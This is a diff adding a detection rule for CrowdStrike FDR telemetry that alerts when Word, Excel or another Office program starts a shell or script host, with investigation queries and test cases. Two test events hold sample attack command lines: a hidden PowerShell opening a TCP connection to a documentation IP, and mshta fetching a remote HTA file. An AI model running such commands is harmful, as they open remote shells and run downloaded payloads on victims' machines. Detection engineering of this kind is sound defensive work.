@@ -1,0 +1,87 @@
+id: endpoint.crowdstrike.office-spawns-shell
+name: Office application started a shell or script host
+description: >
+  Word, Excel, PowerPoint, Outlook, OneNote or another Office program started a command shell, a
+  script host or a signed proxy binary. Office has no ordinary reason to do this; it is what a
+  malicious macro, an embedded object or an exploit in a document does first.
+severity: high
+status: active
+data_sources: ["crowdstrike:fdr"]
+query: |
+  _type=crowdstrike:fdr event_simpleName=(ProcessRollup2 SyntheticProcessRollup2) event_platform=Win ParentBaseFileName:(winword.exe excel.exe powerpnt.exe outlook.exe msaccess.exe mspub.exe onenote.exe visio.exe eqnedt32.exe)
+  ImageFileName:("cmd.exe" "powershell.exe" "pwsh.exe" "wscript.exe" "cscript.exe" "mshta.exe" "rundll32.exe" "regsvr32.exe" "certutil.exe" "bitsadmin.exe" "msbuild.exe" "wmic.exe" "schtasks.exe")
+window: 5m
+every: 1m
+group_by: [aid, UserName]
+dedup: 1h
+tags: [attack.initial-access, attack.t1566.001, attack.execution, attack.t1204.002]
+alert:
+  title: "{{ ParentBaseFileName }} started {{ ImageFileName }} for {{ UserName }} on sensor {{ aid }}"
+  fields:
+    - {label: "Sensor ID", value: "{{ aid }}"}
+    - {label: "User", value: "{{ UserName }}"}
+    - {label: "Image", value: "{{ ImageFileName }}"}
+    - {label: "Command line", value: "{{ CommandLine }}"}
+    - {label: "Parent", value: "{{ ParentBaseFileName }}"}
+    - {label: "Sensor address", value: "{{ aip }}"}
+false_positives:
+  - "Office add-ins and document management plug-ins that shell out."
+  - "Finance macros that call a batch file."
+investigation:
+  - "The parent and the children of this process: _type=crowdstrike:fdr
+    event_simpleName=(ProcessRollup2 SyntheticProcessRollup2) aid={{ aid }} (TargetProcessId={{
+    ParentProcessId }} or ParentProcessId={{ TargetProcessId }}) | table _time, ImageFileName,
+    CommandLine, ParentBaseFileName, UserName"
+  - "Network connections and DNS lookups from the host: _type=crowdstrike:fdr aid={{ aid }}
+    event_simpleName=(NetworkConnectIP4 NetworkConnectIP6 DnsRequest) | stats count() as events by
+    event_simpleName, RemoteAddressIP4, RemotePort, DomainName | sort -events"
+  - "Files the Office process and its children wrote: _type=crowdstrike:fdr aid={{ aid }}
+    event_simpleName=(NewExecutableWritten NewScriptWritten PeFileWritten) | table _time,
+    event_simpleName, TargetFileName"
+references:
+  - "https://github.com/CrowdStrike/FDR"
+  - "https://attack.mitre.org/techniques/T1566/001/"
+  - "https://attack.mitre.org/techniques/T1204/002/"
+author: Trailgrep
+license: Apache-2.0
+tests:
+  - name: "fires when Word starts PowerShell"
+    now: "2026-12-20T10:10:00Z"
+    events:
+      - {"_time": "2026-12-20T10:07:00Z", "_type": "crowdstrike:fdr",
+         "event_simpleName": "ProcessRollup2", "aid": "0a1b2c3d4e5f60718293a4b5c6d7e8f9",
+         "cid": "f9e8d7c6b5a4039281706f5e4d3c2b1a", "aip": "198.51.100.24",
+         "timestamp": "1797761220000", "event_platform": "Win",
+         "ImageFileName": "WindowsPowerShell\\v1.0\\powershell.exe",
+         "CommandLine": "powershell.exe -w hidden -nop -c \"$c=New-Object Net.Sockets.TCPClient('203.0.113.80',443)\"",
+         "ParentBaseFileName": "WINWORD.EXE", "UserName": "alice",
+         "TargetProcessId": "880123456789", "ParentProcessId": "880123400000",
+         "SHA256HashData": "9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08",
+         "UserSid": "S-1-5-21-1111111111-2222222222-3333333333-1105"}
+    expect: {alerts: 1}
+  - name: "fires when Excel starts mshta"
+    now: "2026-12-20T10:10:00Z"
+    events:
+      - {"_time": "2026-12-20T10:07:00Z", "_type": "crowdstrike:fdr",
+         "event_simpleName": "ProcessRollup2", "aid": "0a1b2c3d4e5f60718293a4b5c6d7e8f9",
+         "cid": "f9e8d7c6b5a4039281706f5e4d3c2b1a", "aip": "198.51.100.24",
+         "timestamp": "1797761220000", "event_platform": "Win",
+         "ImageFileName": "\\Device\\HarddiskVolume3\\Windows\\System32\\mshta.exe",
+         "CommandLine": "mshta.exe http://203.0.113.80/x.hta", "ParentBaseFileName": "EXCEL.EXE",
+         "UserName": "alice", "TargetProcessId": "880123456789", "ParentProcessId": "880123400000",
+         "SHA256HashData": "9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08",
+         "UserSid": "S-1-5-21-1111111111-2222222222-3333333333-1105"}
+    expect: {alerts: 1}
+  - name: "quiet when Explorer starts PowerShell"
+    now: "2026-12-20T10:10:00Z"
+    events:
+      - {"_time": "2026-12-20T10:07:00Z", "_type": "crowdstrike:fdr",
+         "event_simpleName": "ProcessRollup2", "aid": "0a1b2c3d4e5f60718293a4b5c6d7e8f9",
+         "cid": "f9e8d7c6b5a4039281706f5e4d3c2b1a", "aip": "198.51.100.24",
+         "timestamp": "1797761220000", "event_platform": "Win",
+         "ImageFileName": "WindowsPowerShell\\v1.0\\powershell.exe",
+         "CommandLine": "powershell.exe", "ParentBaseFileName": "explorer.exe", "UserName": "alice",
+         "TargetProcessId": "880123456789", "ParentProcessId": "880123400000",
+         "SHA256HashData": "9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08",
+         "UserSid": "S-1-5-21-1111111111-2222222222-3333333333-1105"}
+    expect: {alerts: 0}
